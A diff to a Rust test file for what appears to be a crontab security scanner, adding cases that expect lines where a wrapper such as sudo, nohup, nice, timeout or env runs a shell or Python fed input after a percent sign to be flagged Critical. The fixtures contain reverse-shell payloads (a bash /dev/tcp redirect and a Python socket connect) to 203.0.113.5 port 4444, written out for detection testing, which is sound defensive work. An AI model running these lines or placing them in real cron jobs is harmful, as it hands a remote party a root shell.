@@ -112,6 +112,19 @@ fn what_follows_a_percent_in_a_cron_line_is_the_programs_input() {
     // an escaped % is a %, and an ordinary input stays quiet
     assert_eq!(cron("0 3 * * * root tar czf /var/backups/etc-$(date +\\%F).tgz /etc"), None);
     assert_eq!(cron("0 3 * * * root mail -s report root%all is well"), None);
+    // after a wrapper the program is still a shell or an interpreter (0.40.64 judged no input here)
+    let py = "import socket,os,pty;s=socket.socket();s.connect((\"203.0.113.5\",4444))";
+    let sh = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+    for line in [
+        format!("* * * * * root /usr/bin/env python3%{py}"),
+        format!("* * * * * root sudo sh%{sh}"),
+        format!("* * * * * root nohup sh%{sh}"),
+        format!("* * * * * root nice -n 10 sh%{sh}"),
+        format!("* * * * * root timeout 60 sh%{sh}"),
+        format!("* * * * * root env -i PATH=/bin timeout -s KILL 5m python3%{py}"),
+    ] {
+        assert_eq!(cron(&line), Some(Severity::Critical), "{line}");
+    }
 }
 
 #[test]
